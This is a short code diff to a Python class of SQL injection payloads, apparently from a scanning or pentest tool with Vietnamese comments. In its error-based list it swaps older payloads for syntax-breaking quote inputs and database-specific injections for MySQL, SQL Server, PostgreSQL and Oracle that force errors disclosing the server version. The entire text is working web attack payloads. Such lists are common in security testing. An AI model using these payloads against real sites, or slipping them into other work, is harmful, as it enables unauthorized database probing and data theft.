@@ -97,13 +97,18 @@ class SQLiPayloads:
     ]
 
     ERROR_BASED = [
-        
-        "' AND 1=CONVERT(int,(SELECT @@version))--",
-        "' AND 1=CAST((SELECT @@version) AS int)--",
-        "' AND extractvalue(1,concat(0x7e,version()))--",
-        "' AND updatexml(1,concat(0x7e,version()),1)--",
-        "' AND exp(~(SELECT * FROM (SELECT 1)x))--",
-        "' OR 1 GROUP BY CONCAT_WS(0x3a,version(),floor(rand()*2)) HAVING MIN(0)--",
+        #Kích hoạt lỗi cú pháp
+        "'",
+        '"',
+        "1'",
+        #MySQL / MariaDB 
+        "' AND extractvalue(1,concat(0x7e,version()))#",
+        #Microsoft SQL Server 
+        "' AND 1=CONVERT(int,@@version)-- ",
+        #PostgreSQL
+        "' AND 1=CAST(version() AS int)-- ",
+        #Oracle Database 
+        "' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- ",
     ]
 
     POSTGRES_ORDER_BY = [
